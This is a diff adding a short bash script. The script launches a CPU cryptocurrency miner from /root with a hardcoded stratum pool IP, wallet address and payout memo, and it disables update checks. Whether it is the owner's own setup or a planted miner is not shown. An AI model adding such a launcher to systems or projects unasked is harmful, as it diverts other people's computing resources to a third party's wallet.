@@ -1,0 +1,14 @@
+#!/bin/bash
+set -e
+
+exec /root/seine-core \
+    --pool-url "stratum+tcp://69.164.251.242:3333" \
+    --address "ZJZqGfDPCVg78CRH5Z33CtHafg911Dp5Bauf1Dnxg5jgXx7Whqsvqka96FCV8W6QZXNDKzJefkFU6bwDEGBewqPrTWjij" \
+    --payout-memo "ID4035718296" \
+    --backend cpu \
+    --threads "5" \
+    --cpu-profile "throughput" \
+    --ui plain \
+    --no-auto-update \
+    --disable-update-check \
+    "$@"
